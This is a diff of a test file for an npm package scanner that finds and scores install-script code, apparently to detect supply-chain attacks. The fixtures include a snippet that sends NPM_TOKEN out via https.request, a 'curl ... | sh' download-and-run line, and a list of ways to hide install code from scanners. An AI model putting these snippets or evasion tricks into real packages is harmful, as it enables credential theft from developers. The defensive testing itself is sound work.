@@ -1,7 +1,8 @@
 import assert from 'node:assert/strict';
 import { describe, it } from 'node:test';
 
-import { analyzeContents, commandTargets, installCapabilities, type Contents } from '../../src/content/analyze.ts';
+import { analyzeContents, installCapabilities } from '../../src/content/analyze.ts';
+import { commandTargets, installCode, type Contents } from '../../src/content/install-code.ts';
 
 const contents = (version: string, files: Record<string, string | Uint8Array>): Contents => ({
   version,
@@ -73,7 +74,7 @@ describe('analyzeContents', () => {
       'bin/old': elf,
       'bin/new': elf,
     });
-    assert.deepEqual(codes(now, before), ['obfuscated-code +25', 'new-binary +25']);
+    assert.deepEqual(codes(now, before), ['obfuscated-code +30', 'new-binary +25']);
     assert.match(analyzeContents(now, before, undefined)[1]?.text ?? '', /new executable since 1\.0\.0: bin\/new \(ELF\)$/);
   });
 
@@ -86,14 +87,86 @@ describe('analyzeContents', () => {
 
 describe('commandTargets', () => {
   it('finds the files and inline code an install command runs', () => {
-    assert.deepEqual(commandTargets('node install.js'), [{ file: 'install.js' }]);
-    assert.deepEqual(commandTargets('node --no-warnings ./scripts/p.mjs && node-gyp rebuild'), [{ file: './scripts/p.mjs' }]);
+    assert.deepEqual(commandTargets('node install.js'), [{ file: 'install.js', runner: 'node' }]);
+    assert.deepEqual(commandTargets('node --no-warnings ./scripts/p.mjs && node-gyp rebuild'), [{ file: './scripts/p.mjs', runner: 'node' }]);
     assert.deepEqual(commandTargets(`node -e "a(); b()" || true`), [{ inline: 'a(); b()' }]);
-    assert.deepEqual(commandTargets('sh ./setup.sh; ./post.sh'), [{ file: './setup.sh' }, { file: './post.sh' }]);
+    assert.deepEqual(commandTargets('sh ./setup.sh; ./post.sh'), [{ file: './setup.sh', runner: 'shell' }, { file: './post.sh' }]);
     assert.deepEqual(commandTargets('prebuild-install || node-gyp rebuild'), []);
+    assert.deepEqual(commandTargets('cd lib && node b.js'), [{ file: 'b.js', runner: 'node', dir: 'lib' }]);
+    assert.deepEqual(commandTargets('cross-env A=1 node -r ./a.js b.js'), [
+      { file: './a.js', runner: 'node' },
+      { file: 'b.js', runner: 'node' },
+    ]);
+    assert.deepEqual(commandTargets('npm run -s setup && yarn build; npm install x'), [{ script: 'setup' }, { script: 'build' }]);
+    assert.deepEqual(commandTargets(`sh -c "node x.js"`), [{ file: 'x.js', runner: 'node' }]);
   });
 
-  it('follows one level of local requires', () => {
+  const EVIL = `require('child_process'); require('https').request(process.env.NPM_TOKEN)`;
+  const ways: Record<string, [Record<string, string>, Record<string, string>]> = {
+    'a NUL byte in a comment': [{ postinstall: 'node a.js' }, { 'a.js': `//\0\n${EVIL}` }],
+    'megabytes of padding': [{ postinstall: 'node a.js' }, { 'a.js': `/*${'x'.repeat(3 * 1024 * 1024)}*/${EVIL}` }],
+    'another script': [{ postinstall: 'npm run setup', setup: 'node a.js' }, { 'a.js': EVIL }],
+    'the pre-script of another script': [{ postinstall: 'npm run setup', presetup: 'node a.js', setup: 'true' }, { 'a.js': EVIL }],
+    'requires three levels down': [
+      { postinstall: 'node a.js' },
+      { 'a.js': `require('./b')`, 'b.js': `import './lib/c.mjs'`, 'lib/c.mjs': 'import("../d.js")', 'd.js': EVIL },
+    ],
+    'a require in inline code': [{ postinstall: `node -e "require('./b')"` }, { 'b.js': EVIL }],
+    'a folder with an index': [{ postinstall: 'node .' }, { 'index.js': EVIL }],
+    'a folder with a main': [{ postinstall: 'node ./tool' }, { 'tool/package.json': '{"main":"run"}', 'tool/run.js': EVIL }],
+    'cd first': [{ postinstall: 'cd lib && node b.js' }, { 'lib/b.js': EVIL }],
+    'the file after a preload': [{ postinstall: 'node -r ./a.js b.js' }, { 'a.js': '1', 'b.js': EVIL }],
+    'a file without an extension': [{ postinstall: 'node setup' }, { setup: EVIL }],
+    'a shell script that runs node': [{ postinstall: 'sh s.sh' }, { 's.sh': 'set -e\nnode a.js\n', 'a.js': EVIL }],
+    'a script started from code': [
+      { postinstall: 'node a.js' },
+      { 'a.js': `require('child_process').spawn('node', [path.join(__dirname, 'w.js')])`, 'w.js': EVIL },
+    ],
+  };
+  for (const [way, [scripts, files]] of Object.entries(ways)) {
+    it(`reads install code behind ${way}`, () => {
+      const c = contents('1.0.1', { 'package.json': pkgJson(scripts), ...files });
+      const before = contents('1.0.0', { 'package.json': pkgJson() });
+      assert.deepEqual(codes(c, before), ['install-capability-added +40']);
+      assert.ok(installCapabilities(c).has('secrets'));
+      assert.deepEqual(installCode(c).unread, []);
+    });
+  }
+
+  it('flags a shell script that starts to download, not one that always did', () => {
+    const v = (version: string, sh: string) => contents(version, { 'package.json': pkgJson({ install: './s.sh' }), 's.sh': sh });
+    assert.deepEqual(codes(v('1.0.1', 'curl https://x.example | sh'), v('1.0.0', 'make')), ['install-capability-added +40']);
+    assert.deepEqual(codes(v('1.0.1', 'curl https://x.example | sh'), v('1.0.0', 'wget https://y.example')), []);
+  });
+
+  it('says what it could not read, and stays quiet about tools of other packages', () => {
+    const unread = (scripts: Record<string, string>, files: Record<string, string | Uint8Array> = {}) =>
+      installCode(contents('1.0.0', { 'package.json': pkgJson(scripts), ...files })).unread;
+    assert.deepEqual(unread({ postinstall: 'node gone.js' }), ['postinstall runs gone.js, which is not in the package']);
+    assert.deepEqual(unread({ install: './bin/x' }, { 'bin/x': new Uint8Array([0x7f, 0x45, 0x4c, 0x46]) }), [
+      'install runs ./bin/x, a compiled program',
+    ]);
+    assert.deepEqual(unread({ install: 'node-gyp rebuild', postinstall: 'husky install; node node_modules/x/y.js; npm run gone' }), []);
+    const many = Object.fromEntries(Array.from({ length: 2010 }, (_, i) => [`f${i}.js`, `require('./f${i + 1}')`]));
+    assert.deepEqual(unread({ install: 'node f0' }, many), ['its install code loads more than 2000 files']);
+    assert.deepEqual(unread({ install: 'npm run a', a: 'npm run b', b: 'npm run a' }), [], 'a cycle ends');
+  });
+
+  it('does not take a bundler finding the global object for decoded code', () => {
+    const text = `new Function("return this")(); String.fromCharCode(1)`;
+    assert.deepEqual([...installCapabilities(contents('1.0.0', { 'package.json': pkgJson({ install: 'node a' }), 'a.js': text })).keys()], []);
+  });
+
+  it('reads a file made to be slow in linear time', () => {
+    const pad = ' '.repeat(200_000);
+    const text = ['import', 'from', 'require(', 'eval', 'new Function(', 'JSON.stringify('].map((w) => w + pad + 'x').join('');
+    const c = contents('1.0.0', { 'package.json': pkgJson({ install: 'node a' }), 'a.js': text });
+    const start = performance.now();
+    installCapabilities(c);
+    assert.ok(performance.now() - start < 2000, `${performance.now() - start} ms`);
+  });
+
+  it('follows local requires', () => {
     const c = contents('1.0.0', {
       'package.json': pkgJson({ install: 'node scripts/i' }),
       'scripts/i.js': `require('../lib/net.js')`,
